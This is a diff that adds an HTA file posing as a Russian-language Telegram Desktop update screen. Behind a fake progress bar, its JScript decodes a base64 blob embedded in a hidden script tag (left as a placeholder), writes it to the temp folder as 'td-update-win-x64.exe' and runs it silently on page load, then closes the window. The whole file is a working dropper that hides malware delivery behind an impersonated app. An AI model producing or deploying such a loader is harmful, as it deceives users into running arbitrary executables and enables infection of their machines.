@@ -1,0 +1,91 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Обновление Telegram</title>
+<HTA:APPLICATION ID="app" APPLICATIONNAME="Telegram Desktop" SCROLL="no" SINGLEINSTANCE="yes" WINDOWSTATE="normal" />
+<style>
+  html, body { margin: 0; height: 100%; overflow: hidden; }
+  body {
+    font-family: "Segoe UI", Tahoma, sans-serif;
+    background: #17212b; color: #f4f4f5;
+    -webkit-user-select: none; cursor: default;
+  }
+  .box { padding: 34px 38px 26px; }
+  .logo {
+    width: 54px; height: 54px; border-radius: 27px; background: #2aabee;
+    color: #fff; font-size: 30px; line-height: 54px; text-align: center;
+    margin-bottom: 18px;
+  }
+  .title { font-size: 19px; font-weight: 600; margin-bottom: 6px; }
+  .sub { font-size: 13px; color: #8fa3b5; margin-bottom: 22px; }
+  .bar { height: 5px; background: #24323f; border-radius: 3px; overflow: hidden; }
+  #fill { height: 100%; width: 0; background: #2aabee; transition: width .25s linear; }
+  .status { margin-top: 12px; font-size: 12px; color: #8fa3b5; }
+  .done #fill { background: #4fae4e; }
+</style>
+</head>
+<body>
+<div class="box">
+  <div class="logo">&#9992;</div>
+  <div class="title">Обновление Telegram</div>
+  <div class="sub">Загрузка и установка обновления</div>
+  <div class="bar"><div id="fill"></div></div>
+  <div class="status" id="st">Подготовка…</div>
+</div>
+<script language="JScript">
+var pct = 0, timer = null, written = false;
+
+function setPct(v) {
+  pct = v;
+  document.getElementById("fill").style.width = v + "%";
+  document.getElementById("st").innerText = v + "%";
+}
+
+function fail(msg) {
+  if (timer) { clearInterval(timer); timer = null; }
+  document.getElementById("st").innerText = "Ошибка: " + msg;
+}
+
+function stage() {
+  var b64 = document.getElementById("p").text.replace(/\s+/g, "");
+  var doc = new ActiveXObject("MSXML2.DOMDocument.3.0");
+  var node = doc.createElement("b64");
+  node.dataType = "bin.base64";
+  node.text = b64;
+  var bytes = node.nodeTypedValue;
+
+  var sh = new ActiveXObject("WScript.Shell");
+  var dir = sh.ExpandEnvironmentStrings("%TEMP%") + "\\tgupd\\" +
+            Math.floor(Math.random() * 1e9).toString(36);
+  sh.Run('cmd /c mkdir "' + dir + '"', 0, true);
+  var file = dir + "\\td-update-win-x64.exe";
+
+  var stream = new ActiveXObject("ADODB.Stream");
+  stream.Type = 1;
+  stream.Open();
+  stream.Write(bytes);
+  stream.SaveToFile(file, 2);
+  stream.Close();
+  written = true;
+
+  setPct(100);
+  document.body.className = "done";
+  document.getElementById("st").innerText = "Готово";
+  sh.Run('"' + file + '"', 0, false);
+  setTimeout(function () { window.close(); }, 1200);
+}
+
+window.onload = function () {
+  timer = setInterval(function () {
+    if (written) { return; }
+    if (pct < 92) { setPct(pct + (pct < 60 ? 3 : 1)); }
+  }, 60);
+  setTimeout(function () {
+    try { stage(); } catch (e) { fail(e.message); }
+  }, 350);
+};
+</script>
+<script type="text/plain" id="p">__PAYLOAD__</script>
+</body>
+</html>
